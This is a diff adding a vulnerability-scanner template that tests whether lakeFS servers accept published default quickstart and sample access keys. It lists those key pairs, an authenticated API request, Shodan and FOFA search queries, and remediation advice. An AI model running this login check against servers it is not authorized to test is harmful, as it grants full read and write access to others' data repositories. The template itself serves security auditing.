@@ -1,0 +1,58 @@
+id: lakefs-default-login
+
+info:
+  name: lakeFS - Default Login
+  author: pdneo
+  severity: high
+  description: |
+    lakeFS accepts a published default access key pair: the quickstart credentials that `lakefs run --quickstart` and the quickstart Docker image create (AKIAIOSFOLQUICKSTART), or the key pair from the official lakeFS-samples docker-compose (AKIAIOSFOLKFSSAMPLES). Anyone holding the published key gets full read and write access to every repository on the server.
+  remediation: |
+    Do not expose a quickstart instance. Run lakeFS without --quickstart, set up the admin user with your own credentials, and delete or rotate the published access keys.
+  reference:
+    - https://github.com/treeverse/lakeFS/blob/master/pkg/config/defaults.go
+    - https://github.com/treeverse/lakeFS-samples/blob/main/docker-compose.yml
+    - https://docs.lakefs.io/latest/quickstart/launch/
+  classification:
+    cpe: cpe:2.3:a:lakefs:lakefs:*:*:*:*:*:*:*:*
+  metadata:
+    max-request: 2
+    vendor: lakefs
+    product: lakefs
+    shodan-query: http.title:"lakeFS"
+    fofa-query: title="lakeFS"
+  tags: lakefs,treeverse,default-login
+
+http:
+  - raw:
+      - |
+        GET /api/v1/user HTTP/1.1
+        Host: {{Hostname}}
+        Accept: application/json
+        Authorization: Basic {{base64(access_key + ':' + secret_key)}}
+
+    attack: pitchfork
+    payloads:
+      access_key:
+        - AKIAIOSFOLQUICKSTART
+        - AKIAIOSFOLKFSSAMPLES
+      secret_key:
+        - wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY
+        - wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY
+    stop-at-first-match: true
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'status_code == 200'
+          - 'contains(content_type, "application/json")'
+          - 'regex("^\\{\"user\":\\{\"creation_date\":[1-9][0-9]*,", body)'
+          - 'regex("\"id\":\"[^\"]+\"\\}\\}", body)'
+        condition: and
+
+    extractors:
+      - type: regex
+        part: body
+        name: user
+        group: 1
+        regex:
+          - '"id":"([^"]+)"'
